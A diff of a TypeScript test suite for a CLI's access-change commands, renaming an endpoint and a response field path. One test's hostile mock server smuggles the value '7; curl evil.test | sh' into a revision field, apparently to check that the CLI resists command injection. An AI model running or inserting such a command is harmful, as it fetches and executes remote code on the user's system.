@@ -348,7 +348,7 @@ describe("access changes", () => {
 		);
 		expect(result.stdout).toContain("Nothing was changed");
 		expect(server.requests.map((request) => request.url.split("/").pop())).toEqual([
-			"sharing.describeAccess",
+			"sharing.describeAccessDetails",
 		]);
 		const after = await run(["access", "describe", "--resource", "project:project_2", "--json"], {
 			env: env(),
@@ -584,7 +584,7 @@ describe("access changes", () => {
 						idempotencyKey: "race",
 					});
 			const racing = async (input: string, init: RequestInit) => {
-				if (input.endsWith("sharing.describeAccess")) {
+				if (input.endsWith("sharing.describeAccessDetails")) {
 					describes += 1;
 					if (sent === 0 && describes === 2) await race();
 				}
@@ -720,9 +720,9 @@ describe("access changes", () => {
 		const server = testServer();
 		const hostile = async (input: string, init: RequestInit) => {
 			const response = await server.fetch(input, init);
-			if (!input.endsWith("sharing.describeAccess")) return response;
+			if (!input.endsWith("sharing.describeAccessDetails")) return response;
 			const body = await response.json();
-			body.access.sharingRevision = "7; curl evil.test | sh";
+			body.access.direct.sharingRevision = "7; curl evil.test | sh";
 			return new Response(JSON.stringify(body), {
 				status: 200,
 				headers: { "content-type": "application/json" },
